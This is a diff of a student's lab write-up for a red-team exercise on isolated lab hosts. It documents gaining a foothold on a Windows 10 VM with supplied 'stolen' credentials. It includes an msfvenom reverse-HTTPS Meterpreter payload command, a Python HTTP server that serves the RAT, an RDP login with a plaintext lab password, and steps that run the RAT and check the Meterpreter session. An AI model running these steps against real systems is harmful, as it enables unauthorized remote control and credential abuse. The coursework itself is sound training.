@@ -26,6 +26,8 @@ msfvenom -p windows/x64/meterpreter/reverse_https LHOST=10.17.25 LPORT=33333 -f 
 ```
 
 
+
+
 #### Configure the Listener/Handler:
 ```
 msfconsole -q
@@ -48,9 +50,9 @@ exploit
 `exploit`- Makes the handler listen, launching the module and waiting for the session.
 
 * Output Screenshots:
-<img width="965" height="595" alt="image" src="https://github.com/user-attachments/assets/6807e191-7439-4330-b8b0-747233c68563" />
+<img width="939" height="505" alt="image" src="https://github.com/user-attachments/assets/f441163e-5b86-4510-9b5a-5f3ffd6af9fd" />
 
-<img width="868" height="310" alt="image" src="https://github.com/user-attachments/assets/e422bcc2-f589-46c6-bd84-de17765f5e10" />
+<img width="809" height="272" alt="image" src="https://github.com/user-attachments/assets/acf23791-2283-421c-8ea1-3b3f13a3d3b4" />
 
 
 
@@ -65,27 +67,47 @@ exploit
 **In this scenario, students simulate obtaining valid credentials from a compromised darknet database.**
 
 1. Authentication: Authenticate to the Windows 10 host using the stolen champuser credentials using RDP graphical login for authentication.
-#### Prep on Windows VM:
+
+#### In a second Kali terminal, I go to the folder holding my RAT and serve it:
+```
+python3 -m http.server 8000
+```
+
+
 #### Enable Remote Desktop on your Windows 10 VM through System Properties 
 *  Settings → System → Remote Desktop → toggle **On**
 Output Screenshots:
 <img width="984" height="775" alt="image" src="https://github.com/user-attachments/assets/4ff6150a-4820-4d04-b336-cb928cc50c06" />
 
-#### Verify RDP is listening on port 3389 using the command below on Windows 10:
-* Output Screenshot:
-<img width="719" height="281" alt="image" src="https://github.com/user-attachments/assets/e5871b50-613d-4ab0-aba9-c8599f09e5ea" />
 
-#### Use `xfreerdp3` RDP client to connect to the Windows 10 VM
+#### In Kali use `xfreerdp3` RDP client to connect to the Windows 10 VM
 * Command:
 ```
 xfreerdp3 /v:10.0.17.50 /u:champuser '/p:Ch@mpl@1n!25' /cert:ignore
 ```
 
+* Proof:
+<img width="1502" height="937" alt="image" src="https://github.com/user-attachments/assets/764142f4-3826-4e22-98a1-3dd5222ea8f9" />
+
+
+
+
 
 
 2. Payload Deployment: Once authenticated, open a command prompt and download the RAT binary from the C2 server using standard CLI download utilities.
+* Output Screenshot:
+<img width="1504" height="842" alt="image" src="https://github.com/user-attachments/assets/8084f7b7-7db3-4c09-a474-1bef4c5b9c74" />
+
 3. Execution: Execute the downloaded RAT via the command line to establish a Meterpreter session.
+* Command to execute:
+```
+C:\Users\champuser\Desktop\rat1.exe
+```
+
 4. Verification: Confirm successful deployment by showing on Kali the opened session.
+* Output Screenshot:
+<img width="1478" height="365" alt="image" src="https://github.com/user-attachments/assets/c3c54f4f-0694-4253-8749-2bedc420ce30" />
+
 
 ***
 
@@ -94,7 +116,36 @@ xfreerdp3 /v:10.0.17.50 /u:champuser '/p:Ch@mpl@1n!25' /cert:ignore
 * Interface Usage: No GUI applications may be launched to manage the host, navigate directories, or verify service status. All verification must be achieved through command-line output.
 
 ## Documentation for Phase 1
-* Report Section:
-    - Describe the chosen access vector and the social engineering or credential acquisition premise.
-    - Provide a breakdown of the initial sessions output on the C2 server. Define what each column/field represents (e.g., ID, Type, Information, User, Host).
-    - List the specific CLI commands used to verify the foothold was established as champuser.
+Report Section:
+1. Describe the chosen access vector and the social engineering or credential acquisition premise.
+
+* Vector: Stolen credential access (Option B), Darknet Credential Simulation.
+* Premise: Valid credentials for the standard user champuser were obtained from a compromised darknet database dump. Using those credentials, I the attacker, authenticated directly to the Windows 10 host `(10.0.17.50)` over RDP. A RAT was downloaded from the C2 server `(10.0.17.25)` over the command line and executed to establish a Meterpreter session. This models the common real-world pattern where leaked credentials, rather than an exploit, are the initial foothold.
+
+2. Provide a breakdown of the initial sessions output on the C2 server. Define what each column/field represents (e.g., ID, Type, Information, User, Host).
+#### To get this info I must type: `background` in my meterpreter session:
+* Looks like:
+```
+meterpreter > background
+```
+#### `background` takes me back to the msf prompt where I can then type `sessions`
+* Looks like:
+<img width="1385" height="316" alt="image" src="https://github.com/user-attachments/assets/32ae4efa-07d7-4aec-9ca3-81046ead28c9" />
+
+***
+* Breakdown:
+
+`Id`- The number Metasploit assigns to the session.
+
+`Type`- The kind of session and its architecture, for example `meterpreter x64/windows` tells us it is a full Meterpreter agent running as 64-bit on Windows.
+
+`Information`- The privilege the user has, in this case it displays the user's name and the computer name.
+
+`Connection`- The network path of the session. It displays the C2 server's address and port pointing to the target's address and port.  The left side is the listener and the right side is the target with its ephemeral source port.
+
+
+3. List the specific CLI commands used to verify the foothold was established as champuser.
+* `sysinfo`
+* `getuid`
+* Output Screenshot:
+<img width="948" height="281" alt="image" src="https://github.com/user-attachments/assets/3df51316-7ed4-43e3-87e4-b0a15ea82acb" />
